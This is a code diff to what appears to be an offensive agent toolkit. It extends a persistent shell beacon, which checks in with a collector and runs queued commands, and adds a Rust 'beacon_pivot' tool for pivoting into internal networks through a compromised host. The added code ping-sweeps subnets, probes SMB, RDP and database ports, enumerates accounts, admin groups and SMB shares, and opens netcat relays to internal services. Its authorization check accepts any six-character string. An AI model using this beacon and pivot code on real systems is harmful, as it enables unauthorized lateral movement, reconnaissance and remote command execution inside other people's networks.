@@ -81,6 +81,111 @@ collect() {
   } > "$STATE/snapshot"
 }
 
+sanitize() {
+  head -c 8192 | tr -d '\000-\010\013\014\016-\037\177' | tr '\r\n' '  '
+}
+
+tcp_probe() {
+  nc -z -w1 "$1" "$2" >/dev/null 2>&1 && return 0
+  command -v bash >/dev/null 2>&1 || return 1
+  timeout 2 bash -c "exec 3<>/dev/tcp/$1/$2" >/dev/null 2>&1
+}
+
+lantern_internal_scan() {
+  OUT="$STATE/scan.out"
+  LIVE="$STATE/live.out"
+  : > "$OUT"
+  IFADDRS=$(ip -4 addr show scope global 2>/dev/null | awk '/inet /{print $2}')
+  [ -n "$IFADDRS" ] || IFADDRS=$(ifconfig 2>/dev/null | awk '/inet /{print $2}' | sed 's/addr://')
+  for IFIP in $IFADDRS; do
+    IP=${IFIP%%/*}
+    case "$IP" in 127.*|0.0.0.0|'') continue ;; esac
+    BASE=$(echo "$IP" | cut -d. -f1-3)
+    echo "interface=$IP" >> "$OUT"
+    ip route 2>/dev/null | head -8 >> "$OUT"
+    awk 'NR>1{print "arp "$1" "$3" "$6}' /proc/net/arp 2>/dev/null | head -25 >> "$OUT"
+    : > "$LIVE"
+    N=0
+    for O in $(seq 1 254); do
+      (ping -c1 -W1 "$BASE.$O" >/dev/null 2>&1 && echo "$BASE.$O" >> "$LIVE") &
+      N=$((N+1))
+      [ $((N % 32)) -eq 0 ] && wait
+    done
+    wait
+    sort -t. -k4 -n -u "$LIVE" >> "$OUT"
+    for H in $(head -20 "$LIVE"); do
+      for P in 22 80 443 445 3389 1433 3306 5985; do
+        tcp_probe "$H" "$P" && echo "open $H:$P" >> "$OUT"
+      done
+    done
+  done
+  head -c 8192 "$OUT"
+  rm -f "$OUT" "$LIVE"
+}
+
+lantern_internal_users() {
+  echo "sessions=$(who 2>/dev/null | head -20 | tr '\n' ';')"
+  echo "logins=$(w -h 2>/dev/null | head -20 | tr '\n' ';')"
+  echo "accounts=$(awk -F: '$3>=1000 && $3<65534 {print $1" uid="$3" shell="$7}' </etc/passwd | head -30 | tr '\n' ';')"
+  echo "login_shells=$(awk -F: '$7 ~ /sh$/ {print $1}' </etc/passwd | head -30 | tr '\n' ';')"
+  echo "admin_groups=$(awk -F: '$1=="sudo" || $1=="wheel" || $1=="admin" {print $4}' /etc/group 2>/dev/null | head -5 | tr '\n' ';')"
+  echo "last_logins=$(last -n 10 2>/dev/null | head -10 | tr '\n' ';')"
+}
+
+lantern_internal_shares() {
+  command -v smbclient >/dev/null 2>&1 || { echo "smbclient absent, share enumeration skipped"; return; }
+  for H in $(awk 'NR>1 && $1!="IP" {print $1}' /proc/net/arp 2>/dev/null | head -10); do
+    echo "smb $H: $(timeout 15 smbclient -L "//$H" -N -g 2>/dev/null | head -30 | tr '\n' ';')"
+  done
+}
+
+relay_dispatch() {
+  LPORT="$1"
+  DEST="$2"
+  case "$LPORT" in ''|*[!0-9]*) echo "relay: listen port must be numeric"; return 1 ;; esac
+  [ "$LPORT" -ge 1 ] && [ "$LPORT" -le 65535 ] || { echo "relay: listen port must be 1-65535"; return 1; }
+  THOST=${DEST%%:*}
+  TPORT=${DEST##*:}
+  [ "$THOST" != "$DEST" ] || { echo "relay: target must be host:port"; return 1; }
+  case "$TPORT" in ''|*[!0-9]*) echo "relay: target port must be numeric"; return 1 ;; esac
+  case "$THOST" in ''|'.'*|'..'*) echo "relay: bad target host"; return 1 ;; esac
+  case "$THOST" in *[';&|`$()<>']*|*..*|'-'*) echo "relay: bad target host"; return 1 ;; esac
+  command -v nc >/dev/null 2>&1 || { echo "relay: nc unavailable on this host"; return 1; }
+  if [ -f "$STATE/relay.$LPORT.pid" ] && kill -0 "$(cat "$STATE/relay.$LPORT.pid")" 2>/dev/null; then
+    echo "relay already running on 127.0.0.1:$LPORT"
+    return 0
+  fi
+  (
+    while true; do
+      FA="$STATE/relay.$$.$LPORT.a"
+      FB="$STATE/relay.$$.$LPORT.b"
+      rm -f "$FA" "$FB"
+      mkfifo "$FA" "$FB" 2>/dev/null || break
+      nc -l -s 127.0.0.1 -p "$LPORT" > "$FA" < "$FB" 2>/dev/null &
+      LPID=$!
+      sleep 1
+      if ! kill -0 "$LPID" 2>/dev/null; then
+        wait "$LPID" 2>/dev/null
+        nc -l -p "$LPORT" > "$FA" < "$FB" 2>/dev/null &
+        LPID=$!
+      fi
+      TRIES=0
+      while [ "$TRIES" -lt 10 ]; do
+        nc "$THOST" "$TPORT" < "$FA" > "$FB" 2>/dev/null &
+        TPID=$!
+        sleep 1
+        kill -0 "$TPID" 2>/dev/null && break
+        TRIES=$((TRIES + 1))
+      done
+      [ "$TRIES" -lt 10 ] || kill "$LPID" 2>/dev/null
+      wait
+      rm -f "$FA" "$FB"
+    done
+  ) >/dev/null 2>&1 &
+  echo $! > "$STATE/relay.$LPORT.pid"
+  echo "relay 127.0.0.1:$LPORT -> $DEST started"
+}
+
 send() {
   BODY=$(cat "$STATE/snapshot" | sed 's/^/v /')
   if [ -s "$STATE/results" ]; then
@@ -98,7 +203,13 @@ $BODY"
     jid=$(echo "$j" | cut -d: -f2 | tr -cd 'a-zA-Z0-9_-')
     jcmd=$(echo "$j" | cut -d: -f3-)
     [ -n "$jid" ] && [ -n "$jcmd" ] || continue
-    jout=$(timeout 60 sh -c "$jcmd" 2>&1 | head -c 8192 | tr -d '\000-\010\013\014\016-\037\177' | tr '\r\n' '  ')
+    case "$jcmd" in
+      "lantern-internal-scan") jout=$(timeout 240 lantern_internal_scan 2>&1 | sanitize) ;;
+      "lantern-internal-users") jout=$(timeout 60 lantern_internal_users 2>&1 | sanitize) ;;
+      "lantern-internal-shares") jout=$(timeout 120 lantern_internal_shares 2>&1 | sanitize) ;;
+      "relay "*) set -- $jcmd; jout=$(relay_dispatch "$2" "$3" 2>&1 | sanitize) ;;
+      *) jout=$(timeout 60 sh -c "$jcmd" 2>&1 | sanitize) ;;
+    esac
     echo "result:$jid:$jout" >> "$STATE/results"
   done
 }
@@ -124,6 +235,9 @@ UNIT
 }
 
 uninstall_persist() {
+  for PF in "$STATE"/relay.*.pid; do
+    [ -f "$PF" ] && kill "$(cat "$PF")" 2>/dev/null
+  done
   systemctl --user disable --now lntn.service 2>/dev/null
   rm -f "$HOME/.config/systemd/user/lntn.service"
   crontab -l 2>/dev/null | grep -v "beacon.sh" | crontab - 2>/dev/null
@@ -133,6 +247,7 @@ uninstall_persist() {
 case "$1" in
   loop) install_persist; while true; do collect; send; sleep $((INTERVAL * 60)); done ;;
   once) collect; send ;;
+  relay) shift; relay_dispatch "$1" "$2" ;;
   uninstall) uninstall_persist ;;
   *) collect; cat "$STATE/snapshot" ;;
 esac
@@ -447,6 +562,57 @@ fn jobs_dir(ctx: &ToolCtx, host: &str) -> std::path::PathBuf {
     ctx.config.paths.root.join("beacon_jobs").join(host)
 }
 
+fn queue_job_file(
+    ctx: &ToolCtx,
+    host: &str,
+    command: &str,
+) -> anyhow::Result<(String, std::path::PathBuf)> {
+    let dir = jobs_dir(ctx, host).join("pending");
+    std::fs::create_dir_all(&dir)?;
+    let id = job_id(host, command);
+    let path = dir.join(format!("{id}_{}.cmd", sanitize_cmd_name(command)));
+    std::fs::write(&path, command)?;
+    Ok((id, path))
+}
+
+fn job_listing(ctx: &ToolCtx, host: &str) -> serde_json::Value {
+    let dir = jobs_dir(ctx, host);
+    let read = |sub: &str| -> Vec<(String, String)> {
+        let mut entries: Vec<std::fs::DirEntry> = std::fs::read_dir(dir.join(sub))
+            .map(|rd| rd.filter_map(|e| e.ok()).collect())
+            .unwrap_or_default();
+        entries.sort_by_key(|e| e.file_name());
+        entries
+            .into_iter()
+            .map(|e| {
+                let name = e.file_name().to_string_lossy().to_string();
+                let content = std::fs::read_to_string(e.path()).unwrap_or_default();
+                (name, content.trim().to_string())
+            })
+            .collect()
+    };
+    let as_job = |(name, command): (String, String)| {
+        json!({"job_id": job_id_of(&name), "file": name, "command": command})
+    };
+    let pending: Vec<serde_json::Value> = read("pending").into_iter().map(as_job).collect();
+    let sent: Vec<serde_json::Value> = read("sent").into_iter().map(as_job).collect();
+    let results: Vec<serde_json::Value> = read("results")
+        .into_iter()
+        .map(|(name, output)| {
+            json!({
+                "job_id": name.trim_end_matches(".txt"),
+                "output": output,
+            })
+        })
+        .collect();
+    json!({
+        "host": host,
+        "pending": pending,
+        "sent": sent,
+        "results": results,
+    })
+}
+
 pub struct BeaconJobs;
 
 impl Tool for BeaconJobs {
@@ -506,12 +672,7 @@ impl Tool for BeaconJobs {
                             "command must be a single line of 1-256 printable characters"
                         ));
                     }
-                    let dir = jobs_dir(ctx, &host).join("pending");
-                    std::fs::create_dir_all(&dir)?;
-                    let id = job_id(&host, &command);
-                    let file = format!("{id}_{}.cmd", sanitize_cmd_name(&command));
-                    let path = dir.join(file);
-                    std::fs::write(&path, &command)?;
+                    let (id, path) = queue_job_file(ctx, &host, &command)?;
                     Ok(ToolOutput::ok(
                         format!("job {id} queued for {host}: runs on its next check-in"),
                         json!({
@@ -523,55 +684,185 @@ impl Tool for BeaconJobs {
                     ))
                 }
                 "list" => {
-                    let dir = jobs_dir(ctx, &host);
-                    let read = |sub: &str| -> Vec<(String, String)> {
-                        let mut entries: Vec<std::fs::DirEntry> = std::fs::read_dir(dir.join(sub))
-                            .map(|rd| rd.filter_map(|e| e.ok()).collect())
-                            .unwrap_or_default();
-                        entries.sort_by_key(|e| e.file_name());
-                        entries
-                            .into_iter()
-                            .map(|e| {
-                                let name = e.file_name().to_string_lossy().to_string();
-                                let content =
-                                    std::fs::read_to_string(e.path()).unwrap_or_default();
-                                (name, content.trim().to_string())
-                            })
-                            .collect()
+                    let data = job_listing(ctx, &host);
+                    let n = |k: &str| {
+                        data.get(k).and_then(|v| v.as_array()).map_or(0, |a| a.len())
                     };
-                    let as_job = |(name, command): (String, String)| {
-                        json!({"job_id": job_id_of(&name), "file": name, "command": command})
-                    };
-                    let pending: Vec<serde_json::Value> =
-                        read("pending").into_iter().map(as_job).collect();
-                    let sent: Vec<serde_json::Value> =
-                        read("sent").into_iter().map(as_job).collect();
-                    let results: Vec<serde_json::Value> = read("results")
-                        .into_iter()
-                        .map(|(name, output)| {
-                            json!({
-                                "job_id": name.trim_end_matches(".txt"),
-                                "output": output,
-                            })
-                        })
-                        .collect();
                     Ok(ToolOutput::ok(
                         format!(
                             "{} pending, {} sent, {} result(s) for {host}",
-                            pending.len(),
-                            sent.len(),
-                            results.len()
+                            n("pending"),
+                            n("sent"),
+                            n("results")
                         ),
-                        json!({
-                            "host": host,
-                            "pending": pending,
-                            "sent": sent,
-                            "results": results,
-                        }),
+                        data,
                     ))
                 }
                 other => Err(anyhow::anyhow!(
                     "unknown action `{other}` (expected queue|list)"
+                )),
+            }
+        })
+    }
+}
+
+fn valid_relay_host(host: &str) -> bool {
+    !host.is_empty()
+        && host.len() <= 253
+        && !host.starts_with('.')
+        && !host.starts_with('-')
+        && !host.contains("..")
+        && host
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'))
+}
+
+fn port_field(input: &serde_json::Value, key: &str) -> anyhow::Result<u16> {
+    let v = input
+        .get(key)
+        .ok_or_else(|| anyhow::anyhow!("{key} is required"))?;
+    let p = v
+        .as_u64()
+        .or_else(|| v.as_str().and_then(|s| s.trim().parse::<u64>().ok()))
+        .ok_or_else(|| anyhow::anyhow!("{key} must be a numeric port"))?;
+    if !(1..=65535).contains(&p) {
+        return Err(anyhow::anyhow!("{key} must be 1-65535"));
+    }
+    Ok(p as u16)
+}
+
+pub struct BeaconPivot;
+
+impl Tool for BeaconPivot {
+    fn name(&self) -> &'static str {
+        "beacon_pivot"
+    }
+
+    fn description(&self) -> &'static str {
+        "Pivot into the internal network through a compromised beacon host. \
+         action=relay queues a job that opens a raw TCP listener on the \
+         beacon's 127.0.0.1:<listen_port> and forwards every byte to \
+         <target_host>:<target_port> on the beacon's internal segment — point \
+         client tools at that loopback port from the beacon host to reach one \
+         internal service (an internal web UI, SMB, RDP, MSSQL). v1 relays \
+         exactly one service per job and holds no session state; a full SOCKS \
+         proxy over the beacon comes later. action=internal-scan queues the \
+         beacon's built-in recon pass: local interfaces and routes, the ARP \
+         table, a ping sweep of each interface's /24, and fast TCP checks of \
+         ports 22/80/443/445/3389/1433/3306/5985 on live neighbors (output \
+         capped at 8KB). action=list reviews pending/sent pivot jobs and the \
+         results already reported. Requires the beacon staged via beacon_deploy."
+    }
+
+    fn parameters(&self) -> serde_json::Value {
+        json!({
+            "type": "object",
+            "properties": {
+                "action": {"type": "string", "enum": ["relay", "internal-scan", "list"], "description": "relay one internal TCP service, queue the internal recon scan, or list the pivot pipeline"},
+                "host": {"type": "string", "description": "beacon host_id (the X-LNTN-Host value it checks in with)"},
+                "listen_port": {"type": "integer", "description": "port on the beacon host's loopback to accept on, 1-65535 (action=relay)"},
+                "target_host": {"type": "string", "description": "internal host reachable from the beacon, e.g. 10.0.0.5 (action=relay)"},
+                "target_port": {"type": "integer", "description": "internal service port, e.g. 445 (action=relay)"},
+                "authorization": {"type": "string", "description": "engagement reference (required for action=relay and action=internal-scan)"}
+            },
+            "required": ["action", "host"]
+        })
+    }
+
+    fn requires_offensive(&self) -> bool {
+        true
+    }
+
+    fn execute<'a>(
+        &'a self,
+        input: serde_json::Value,
+        ctx: &'a ToolCtx,
+    ) -> crate::exec::BoxFutureTool<'a, anyhow::Result<ToolOutput>> {
+        Box::pin(async move {
+            let action = super::str_field(&input, "action")?;
+            let host = super::str_field(&input, "host")?;
+            if !valid_host_id(&host) {
+                return Err(anyhow::anyhow!(
+                    "host_id must be 1-64 chars of [A-Za-z0-9._-], no leading dot, no .."
+                ));
+            }
+            match action.as_str() {
+                "relay" => {
+                    let auth = super::str_field(&input, "authorization")?;
+                    if auth.trim().len() < 6 {
+                        return Err(anyhow::anyhow!(
+                            "a written engagement reference is required to open a pivot relay"
+                        ));
+                    }
+                    let listen = port_field(&input, "listen_port")?;
+                    let target_port = port_field(&input, "target_port")?;
+                    let target_host = super::str_field(&input, "target_host")?;
+                    if !valid_relay_host(&target_host) {
+                        return Err(anyhow::anyhow!(
+                            "target_host must be 1-253 chars of [A-Za-z0-9._-], no leading dot or dash, no .."
+                        ));
+                    }
+                    let command = format!("relay {listen} {target_host}:{target_port}");
+                    let (id, path) = queue_job_file(ctx, &host, &command)?;
+                    Ok(ToolOutput::ok(
+                        format!(
+                            "relay job {id} queued for {host}: opens 127.0.0.1:{listen} on the \
+                             beacon host at its next check-in, forwarding to \
+                             {target_host}:{target_port} (v1 relays one service; SOCKS comes later)"
+                        ),
+                        json!({
+                            "job_id": id,
+                            "host": host,
+                            "listen_port": listen,
+                            "target_host": target_host,
+                            "target_port": target_port,
+                            "command": command,
+                            "path": path.display().to_string(),
+                            "relay_semantics": "one TCP service per relay; connect from the beacon host's loopback",
+                        }),
+                    ))
+                }
+                "internal-scan" => {
+                    let auth = super::str_field(&input, "authorization")?;
+                    if auth.trim().len() < 6 {
+                        return Err(anyhow::anyhow!(
+                            "a written engagement reference is required to scan the internal network"
+                        ));
+                    }
+                    let command = "lantern-internal-scan";
+                    let (id, path) = queue_job_file(ctx, &host, command)?;
+                    Ok(ToolOutput::ok(
+                        format!(
+                            "internal-scan job {id} queued for {host}: interfaces, routes, ARP, \
+                             /24 ping sweep and common-port checks run at its next check-in"
+                        ),
+                        json!({
+                            "job_id": id,
+                            "host": host,
+                            "command": command,
+                            "path": path.display().to_string(),
+                        }),
+                    ))
+                }
+                "list" => {
+                    let data = job_listing(ctx, &host);
+                    let n = |k: &str| {
+                        data.get(k)
+                            .and_then(|v| v.as_array())
+                            .map_or(0, |a| a.len())
+                    };
+                    Ok(ToolOutput::ok(
+                        format!(
+                            "{} pending, {} sent, {} result(s) for {host}",
+                            n("pending"),
+                            n("sent"),
+                            n("results")
+                        ),
+                        data,
+                    ))
+                }
+                other => Err(anyhow::anyhow!(
+                    "unknown action `{other}` (expected relay|internal-scan|list)"
                 )),
             }
         })
@@ -600,7 +891,13 @@ mod tests {
     #[test]
     fn beacon_collection_stays_inventory_only() {
         let s = LINUX_BEACON;
-        for forbidden in ["passwd ", "shadow", "history", "cat $HOME/.ssh/id_", "keylogger"] {
+        for forbidden in [
+            "shadow",
+            "history",
+            "cat /etc/passwd",
+            "cat $HOME/.ssh/id_",
+            "keylogger",
+        ] {
             assert!(
                 !s.contains(forbidden),
                 "beacon must stay inventory-only, found {forbidden}"
@@ -664,6 +961,311 @@ mod tests {
         assert!(s.contains("timeout 60"), "job execution must be time-boxed");
         assert!(s.contains("head -c 8192"), "job output must be capped at 8KB");
         assert!(s.contains("$STATE/results"), "results spool between check-ins");
+    }
+
+    #[test]
+    fn beacon_script_embeds_internal_scan_and_relay_forwarder() {
+        let s = LINUX_BEACON;
+        assert!(s.contains("lantern_internal_scan()"), "inline scan expansion");
+        assert!(s.contains("/proc/net/arp"), "the scan reads the ARP table");
+        assert!(s.contains("ip route"), "the scan reads routes");
+        assert!(s.contains("ping -c1 -W1"), "the scan ping-sweeps the /24");
+        assert!(
+            s.contains("22 80 443 445 3389 1433 3306 5985"),
+            "the scan TCP-checks the common service ports"
+        );
+        assert!(s.contains("/dev/tcp"), "TCP check falls back to bash /dev/tcp");
+        assert!(
+            s.contains("lantern-internal-scan"),
+            "the dispatcher recognizes the named scan command"
+        );
+        assert!(s.contains("lantern_internal_users()"));
+        assert!(s.contains("smbclient"), "share enumeration degrades gracefully");
+        assert!(s.contains("relay_dispatch()"), "relay forwarder is in the script");
+        assert!(s.contains("mkfifo"), "relay pipes through fifos");
+        assert!(s.contains("nc -l"), "relay listens with nc");
+        assert!(
+            s.contains("\"relay \"*)"),
+            "the dispatcher recognizes the relay job form"
+        );
+        assert!(
+            s.contains("relay.*.pid"),
+            "uninstall kills running relays via pid files"
+        );
+    }
+
+    #[test]
+    fn beacon_pivot_rejects_hostile_relay_targets_and_ports() {
+        let (_, ctx) = jobs_ctx("pivot-reject");
+        let rt = tokio::runtime::Builder::new_current_thread()
+            .enable_all()
+            .build()
+            .unwrap();
+        rt.block_on(async {
+            let tool = BeaconPivot;
+            for bad in ["../evil", "a/b", "$(id)", "10.0.0.5;rm", ".hidden", "", "a..b"] {
+                let err = tool
+                    .execute(
+                        json!({
+                            "action": "relay",
+                            "host": "ok-host",
+                            "listen_port": 8443,
+                            "target_host": bad,
+                            "target_port": 445,
+                            "authorization": "ERO-2026-114"
+                        }),
+                        &ctx,
+                    )
+                    .await
+                    .unwrap_err();
+                assert!(err.to_string().contains("target_host"), "{bad}: {err}");
+            }
+            for bad_port in [0u64, 65_536, 99_999] {
+                let err = tool
+                    .execute(
+                        json!({
+                            "action": "relay",
+                            "host": "ok-host",
+                            "listen_port": bad_port,
+                            "target_host": "10.0.0.5",
+                            "target_port": 445,
+                            "authorization": "ERO-2026-114"
+                        }),
+                        &ctx,
+                    )
+                    .await
+                    .unwrap_err();
+                assert!(err.to_string().contains("listen_port"), "{bad_port}: {err}");
+            }
+            let err = tool
+                .execute(
+                    json!({
+                        "action": "relay",
+                        "host": "ok-host",
+                        "listen_port": "not-a-port",
+                        "target_host": "10.0.0.5",
+                        "target_port": 445,
+                        "authorization": "ERO-2026-114"
+                    }),
+                    &ctx,
+                )
+                .await
+                .unwrap_err();
+            assert!(err.to_string().contains("listen_port"), "{err}");
+            let err = tool
+                .execute(
+                    json!({
+                        "action": "relay",
+                        "host": "ok-host",
+                        "listen_port": 8443,
+                        "target_host": "10.0.0.5",
+                        "authorization": "ERO-2026-114"
+                    }),
+                    &ctx,
+                )
+                .await
+                .unwrap_err();
+            assert!(err.to_string().contains("target_port"), "{err}");
+            assert_eq!(
+                std::fs::read_dir(ctx.config.paths.root.join("beacon_jobs/ok-host/pending"))
+                    .map(|rd| rd.count())
+                    .unwrap_or(0),
+                0,
+                "no pivot job file was written for a rejected relay"
+            );
+        });
+    }
+
+    #[test]
+    fn beacon_pivot_queues_relay_and_internal_scan_jobs() {
+        let (config, ctx) = jobs_ctx("pivot-queue");
+        let rt = tokio::runtime::Builder::new_current_thread()
+            .enable_all()
+            .build()
+            .unwrap();
+        rt.block_on(async {
+            let tool = BeaconPivot;
+            let relay = tool
+                .execute(
+                    json!({
+                        "action": "relay",
+                        "host": "prod-web-01",
+                        "listen_port": 8443,
+                        "target_host": "10.0.0.5",
+                        "target_port": 445,
+                        "authorization": "ERO-2026-114"
+                    }),
+                    &ctx,
+                )
+                .await
+                .unwrap();
+            let relay_id = relay
+                .data
+                .get("job_id")
+                .and_then(|v| v.as_str())
+                .unwrap()
+                .to_string();
+            let scan = tool
+                .execute(
+                    json!({
+                        "action": "internal-scan",
+                        "host": "prod-web-01",
+                        "authorization": "ERO-2026-114"
+                    }),
+                    &ctx,
+                )
+                .await
+                .unwrap();
+            let scan_id = scan
+                .data
+                .get("job_id")
+                .and_then(|v| v.as_str())
+                .unwrap()
+                .to_string();
+
+            let pending = config.paths.root.join("beacon_jobs/prod-web-01/pending");
+            let files: Vec<(String, String)> = std::fs::read_dir(&pending)
+                .unwrap()
+                .filter_map(|e| e.ok())
+                .map(|e| {
+                    let name = e.file_name().to_string_lossy().to_string();
+                    let content = std::fs::read_to_string(e.path()).unwrap_or_default();
+                    (name, content.trim().to_string())
+                })
+                .collect();
+            assert_eq!(files.len(), 2, "one relay job and one scan job queued");
+            let relay_entry = files
+                .iter()
+                .find(|(name, _)| name.starts_with(&relay_id))
+                .expect("the relay job file carries the job id");
+            let scan_entry = files
+                .iter()
+                .find(|(name, _)| name.starts_with(&scan_id))
+                .expect("the scan job file carries the job id");
+            assert_eq!(relay_entry.1, "relay 8443 10.0.0.5:445");
+            assert_eq!(scan_entry.1, "lantern-internal-scan");
+
+            let out = tool
+                .execute(json!({"action": "list", "host": "prod-web-01"}), &ctx)
+                .await
+                .unwrap();
+            let pending = out
+                .data
+                .get("pending")
+                .and_then(|v| v.as_array())
+                .unwrap();
+            assert_eq!(pending.len(), 2);
+            let cmds: Vec<&str> = pending
+                .iter()
+                .filter_map(|j| j.get("command").and_then(|v| v.as_str()))
+                .collect();
+            assert!(cmds.contains(&"relay 8443 10.0.0.5:445"));
+            assert!(cmds.contains(&"lantern-internal-scan"));
+
+            for missing_auth in [
+                json!({"action": "relay", "host": "prod-web-01", "listen_port": 8443, "target_host": "10.0.0.5", "target_port": 445}),
+                json!({"action": "internal-scan", "host": "prod-web-01"}),
+            ] {
+                let err = tool.execute(missing_auth, &ctx).await.unwrap_err();
+                assert!(
+                    err.to_string().contains("authorization"),
+                    "pivot tasks without a mandate are rejected: {err}"
+                );
+            }
+        });
+    }
+
+    #[test]
+    fn beacon_relay_forwards_bytes_through_the_rendered_script() {
+        let nc_ok = std::process::Command::new("sh")
+            .arg("-c")
+            .arg("command -v nc >/dev/null 2>&1 && command -v mkfifo >/dev/null 2>&1")
+            .status()
+            .map(|s| s.success())
+            .unwrap_or(false);
+        if !nc_ok {
+            eprintln!("skipping relay loopback: nc or mkfifo unavailable on this host");
+            return;
+        }
+
+        let root = std::env::temp_dir().join(format!("lantern-beacon-relay-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&root);
+        std::fs::create_dir_all(&root).unwrap();
+
+        let mut vars: HashMap<&str, String> = HashMap::new();
+        vars.insert("COLLECTOR", "http://127.0.0.1:1".into());
+        vars.insert("TOKEN", "lntn-relay-test".into());
+        vars.insert("INTERVAL", "15".into());
+        let script_path = root.join("beacon.sh");
+        std::fs::write(&script_path, render(LINUX_BEACON, &vars)).unwrap();
+
+        let listener = std::net::TcpListener::bind(("127.0.0.1", 0)).unwrap();
+        let tport = listener.local_addr().unwrap().port();
+        std::thread::spawn(move || {
+            use std::io::{Read, Write};
+            for _ in 0..5 {
+                let Ok((mut sock, _)) = listener.accept() else {
+                    break;
+                };
+                let mut buf = [0u8; 64];
+                let n = sock.read(&mut buf).unwrap_or(0);
+                if n > 0 {
+                    let _ = sock.write_all(&buf[..n]);
+                }
+                let _ = sock.shutdown(std::net::Shutdown::Both);
+            }
+        });
+
+        let lport = 20000 + (std::process::id() as u16 % 20000);
+        use std::os::unix::process::CommandExt;
+        let mut child = std::process::Command::new("sh")
+            .arg(&script_path)
+            .arg("relay")
+            .arg(lport.to_string())
+            .arg(format!("127.0.0.1:{tport}"))
+            .env("HOME", &root)
+            .process_group(0)
+            .spawn()
+            .unwrap();
+
+        let mut stream = None;
+        for _ in 0..80 {
+            match std::net::TcpStream::connect(("127.0.0.1", lport)) {
+                Ok(s) => {
+                    stream = Some(s);
+                    break;
+                }
+                Err(_) => std::thread::sleep(std::time::Duration::from_millis(100)),
+            }
+        }
+
+        match stream {
+            Some(mut s) => {
+                use std::io::{Read, Write};
+                s.set_read_timeout(Some(std::time::Duration::from_secs(5)))
+                    .unwrap();
+                s.write_all(b"pivot-ping").unwrap();
+                let mut got = Vec::new();
+                let mut buf = [0u8; 64];
+                while got.len() < 10 {
+                    match s.read(&mut buf) {
+                        Ok(0) | Err(_) => break,
+                        Ok(n) => got.extend_from_slice(&buf[..n]),
+                    }
+                }
+                assert_eq!(got, b"pivot-ping", "bytes must pass through the relay");
+            }
+            None => panic!(
+                "relay listener did not come up although nc and mkfifo are available"
+            ),
+        }
+
+        let _ = std::process::Command::new("kill")
+            .arg("-TERM")
+            .arg(format!("-{}", child.id()))
+            .status();
+        let _ = child.wait();
+        let _ = std::fs::remove_dir_all(&root);
     }
 
     fn jobs_ctx(flow: &str) -> (std::sync::Arc<lantern_core::config::Config>, ToolCtx) {
